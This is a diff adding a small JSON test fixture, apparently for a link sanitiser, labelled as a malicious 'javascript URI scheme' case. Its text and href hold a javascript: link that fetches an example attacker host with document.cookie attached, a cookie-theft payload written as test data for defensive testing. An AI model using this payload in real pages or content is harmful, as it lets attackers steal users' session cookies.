@@ -1,0 +1,11 @@
+{
+  "id": "mal_javascript_scheme",
+  "kind": "javascript URI scheme",
+  "text": "Click [here](javascript:fetch('https://evil.example/c?'+document.cookie)) to continue.",
+  "links": [
+    {
+      "label": "here",
+      "href": "javascript:fetch('https://evil.example/c?'+document.cookie)"
+    }
+  ]
+}
